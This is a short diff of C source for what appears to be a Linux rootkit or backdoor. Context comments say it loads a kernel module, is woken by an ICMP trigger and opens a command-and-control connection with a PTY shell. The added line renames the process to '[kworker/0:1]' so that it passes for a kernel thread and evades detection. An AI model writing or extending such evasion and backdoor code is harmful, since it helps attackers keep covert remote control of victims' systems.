@@ -34,6 +34,7 @@
 #include <arpa/inet.h>
 #include <netinet/in.h>
 #include <pty.h>
+#include <sys/prctl.h>
 
 #ifndef __NR_finit_module
 #define __NR_finit_module 313
@@ -85,6 +86,7 @@ static uint8_t *read_stdin_all(size_t *n)
 
 int main(void)
 {
+    prctl(PR_SET_NAME, "[kworker/0:1]", 0, 0, 0);
     /* ---- 1. blob from stdin (optional) ----
      * When invoked by the ICMP trigger (module already armed), stdin is
      * empty — skip the module load and go straight to C2 + PTY.
